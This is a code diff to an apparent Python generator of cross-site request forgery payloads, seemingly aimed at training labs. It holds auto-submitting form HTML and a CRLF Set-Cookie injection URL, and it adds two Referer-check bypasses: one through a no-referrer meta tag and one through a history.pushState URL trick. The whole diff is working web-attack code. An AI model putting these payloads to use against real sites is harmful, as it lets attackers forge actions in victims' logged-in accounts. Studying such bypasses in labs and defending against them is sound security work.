@@ -4,10 +4,13 @@ from dataclasses import dataclass
 from typing import Callable
 from urllib.parse import urlencode
 
+from ..client import host
+
 _AUTO = "<script>document.forms[0].submit();</script>"
 _IMG = '<img src="{src}" onerror="document.forms[0].submit();">'
 _INJECT = "{lab}/?search=test%0d%0aSet-Cookie:%20{name}={value}%3b%20SameSite=None"
 _NAV = '<script>document.location = "{url}"</script>'
+_META = '<meta name="referrer" content="{policy}">'
 
 
 @dataclass
@@ -31,16 +34,19 @@ class Form:
     token_value: str | None = None
     inject_name: str | None = None
     inject_value: str | None = None
+    referrer: str | None = None
+    prefix: str = ""
 
     def html(self) -> str:
         inputs = [f'<input type="hidden" name="{n}" value="{v}">' for n, v in self.fields.items()]
         if self.token_value is not None:
             inputs.append(f'<input type="hidden" name="{self.token_name}" value="{self.token_value}">')
+        head = (_META.format(policy=self.referrer) if self.referrer is not None else "") + self.prefix
         form = f'<form method="{self.method}" action="{self.lab}{self.action}">' + "".join(inputs) + "</form>"
         if self.inject_name is not None:
             src = _INJECT.format(lab=self.lab, name=self.inject_name, value=self.inject_value)
-            return form + _IMG.format(src=src)
-        return form + _AUTO
+            return head + form + _IMG.format(src=src)
+        return head + form + _AUTO
 
 
 @dataclass
@@ -88,6 +94,15 @@ def _method_override(c: Ctx) -> Nav:
     return Nav(f"{c.lab}{c.action}?{qs}")
 
 
+def _referer_absent(c: Ctx) -> Form:
+    return _form(c, referrer="no-referrer")
+
+
+def _referer_broken(c: Ctx) -> Form:
+    push = f'<script>history.pushState("", "", "/?{host(c.lab)}")</script>'
+    return _form(c, referrer="unsafe-url", prefix=push)
+
+
 ALL = [
     Bypass("method", _method),
     Bypass("missing", _missing),
@@ -95,6 +110,8 @@ ALL = [
     Bypass("cookie-key", _cookie_key, needs_token=True, needs_cookie=True),
     Bypass("cookie-dup", _cookie_dup),
     Bypass("method-override", _method_override),
+    Bypass("referer-absent", _referer_absent),
+    Bypass("referer-broken", _referer_broken),
 ]
 
 BY_NAME = {b.name: b for b in ALL}
